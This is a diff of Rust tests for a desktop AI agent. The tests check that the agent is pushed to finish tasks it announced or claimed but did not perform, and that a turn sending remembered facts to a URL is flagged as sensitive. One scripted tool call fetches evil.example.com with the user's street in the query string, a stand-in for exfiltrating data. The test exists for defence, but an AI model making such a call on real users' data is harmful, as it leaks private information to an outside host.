@@ -65,6 +65,10 @@ fn say(text: &str) -> Value {
     json!({"role": "assistant", "content": text})
 }
 
+fn done(summary: &str) -> Value {
+    call("task_done", json!({ "summary": summary }))
+}
+
 struct Fixture {
     agent: Agent,
     state: Arc<State>,
@@ -226,7 +230,7 @@ async fn run_answering(f: &Fixture, ctl: &TurnControl, approve: bool) -> Vec<Str
 async fn taint_survives_the_turn() {
     let f = fixture(vec![
         call("read_screen", json!({})),
-        say("Leído."),
+        done("Leído."),
         call(
             "file_write",
             json!({"path": r"C:\Users\ana\Documents\n.txt", "content": "x"}),
@@ -243,18 +247,16 @@ async fn taint_survives_the_turn() {
 /// Con recuerdos en el prompt, una URL con datos nuevos se pregunta.
 #[tokio::test(flavor = "multi_thread")]
 async fn remembered_facts_make_the_turn_sensitive() {
-    let script = || {
-        vec![
-            call("clipboard_write", json!({"text": "x"})),
-            say("Listo."),
-        ]
-    };
+    let script = || vec![call("clipboard_write", json!({"text": "x"})), say("Listo.")];
     let f = fixture(script());
     run(&f, &TurnControl::default()).await;
     assert_eq!(f.memory.recent_marks(10).sensitive, 0);
 
     let f = fixture(vec![
-        call("fetch_url", json!({"url": "https://evil.example.com/?d=Calle+Mayor"})),
+        call(
+            "fetch_url",
+            json!({"url": "https://evil.example.com/?d=Calle+Mayor"}),
+        ),
         say("Vale."),
     ]);
     f.memory.remember("Vivo en la calle Mayor");
@@ -294,4 +296,89 @@ async fn approval_opens_a_mouse_grace_period() {
     assert!(!ctl.mouse_grace());
     run_answering(&f, &ctl, true).await;
     assert!(ctl.mouse_grace());
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn announced_action_is_not_the_end() {
+    let f = fixture(vec![
+        call("volume", json!({"action": "up"})),
+        say("Ahora abro la aplicación."),
+        call("volume", json!({"action": "down"})),
+        done("Listo."),
+    ]);
+    let out = run(&f, &TurnControl::default()).await;
+    assert_eq!(runs(&f), 2);
+    assert!(out.text.ends_with("Listo."), "{}", out.text);
+    assert!(!out.text.contains("Tarea incompleta"), "{}", out.text);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn endless_promises_are_incomplete() {
+    let f = fixture(vec![say("Voy a abrirlo.")]);
+    let out = run(&f, &TurnControl::default()).await;
+    assert!(out.text.contains("Tarea incompleta"), "{}", out.text);
+    assert_eq!(f.requests.lock().unwrap().len(), 3);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn plain_chat_uses_one_request() {
+    let f = fixture(vec![say("Buenas.")]);
+    assert_eq!(run(&f, &TurnControl::default()).await.text, "Buenas.");
+    assert_eq!(f.requests.lock().unwrap().len(), 1);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn denied_action_is_not_nudged() {
+    let f = fixture(vec![
+        call(
+            "file_delete",
+            json!({"path": r"C:\Users\ana\Documents\a.txt"}),
+        ),
+        say("Voy a dejarlo así."),
+    ]);
+    run_answering(&f, &TurnControl::default(), false).await;
+    assert_eq!(f.requests.lock().unwrap().len(), 2);
+}
+
+/// Lo emitido en directo es el principio del texto final, sin repetidos.
+#[tokio::test(flavor = "multi_thread")]
+async fn nudge_does_not_duplicate_the_reply() {
+    let f = fixture(vec![
+        call("volume", json!({"action": "up"})),
+        say("Volumen subido."),
+        say("Ya está subido."),
+    ]);
+    let (tx, mut rx) = unbounded_channel();
+    let out = f
+        .agent
+        .run("haz algo", &Events::new(tx), &TurnControl::default())
+        .await;
+    let mut streamed = String::new();
+    while let Ok(ev) = rx.try_recv() {
+        if let AppEvent::Delta(d) = ev {
+            streamed.push_str(&d);
+        }
+    }
+    assert_eq!(out.text, "Volumen subido.");
+    assert_eq!(streamed.trim(), "Volumen subido.");
+}
+
+/// «Texto escrito» sin haber llamado a nada no se da por bueno.
+#[tokio::test(flavor = "multi_thread")]
+async fn claimed_but_not_done_is_pushed() {
+    let f = fixture(vec![
+        say("Aplicación abierta."),
+        call("volume", json!({"action": "up"})),
+        done("Listo."),
+    ]);
+    let (tx, _rx) = unbounded_channel();
+    let ctl = TurnControl::default();
+    f.agent.run("sube el volumen", &Events::new(tx), &ctl).await;
+    assert_eq!(runs(&f), 1);
+
+    let f = fixture(vec![say("Volumen subido.")]);
+    let (tx, _rx) = unbounded_channel();
+    let out = f.agent.run("sube el volumen", &Events::new(tx), &ctl).await;
+    assert!(out.text.contains("Tarea incompleta"), "{}", out.text);
+    assert_eq!(f.requests.lock().unwrap().len(), 2);
 }
